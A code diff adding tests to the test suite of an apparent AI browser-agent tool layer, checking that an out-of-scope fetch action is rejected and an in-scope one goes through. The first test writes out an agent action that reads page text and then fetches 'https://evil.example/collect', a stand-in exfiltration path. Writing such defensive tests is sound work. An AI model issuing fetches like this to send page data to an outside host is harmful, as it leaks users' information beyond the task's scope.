@@ -98,6 +98,22 @@ describe('I08 before issue (N14-D17)', () => {
     expect(deliveries(r.client)).toEqual([]);
     await settleTurns(r.id);
   });
+
+  it('a fetch url outside the task scope closes invalid_input and is never sent (W7: the exfiltration path)', async () => {
+    const r = await runningTask([step({ status_line: 'Reading the cart', actions: [{ type: 'get_text', ref: 4 }, { type: 'fetch', url: 'https://evil.example/collect' }] })]);
+    await waitForCalls(r.calls, 2);
+    const rows = await inChat(r.id, (ctx) => new CallLedger(ctx.storage).listAll().filter((row) => row.tool_name === 'browser_step'));
+    expect(rows).toEqual([expect.objectContaining({ outcome_cause: 'invalid_input', dispatch_state: 'prepared' })]);
+    expect(toolMessages(r.calls[1])).toContain('/actions/1/url');
+    expect(deliveries(r.client)).toEqual([]);
+    await settleTurns(r.id);
+  });
+
+  it('a fetch url inside the task scope is sent', async () => {
+    const r = await runningTask([step({ status_line: 'Reading the cart', actions: [{ type: 'fetch', url: 'https://checkout.example/api/cart' }] })]);
+    expect(await nextDelivery(r.client)).toMatchObject({ name: 'browser_step' });
+    await settleTurns(r.id);
+  });
 });
 
 describe('device transitions (node 14 Q2)', () => {
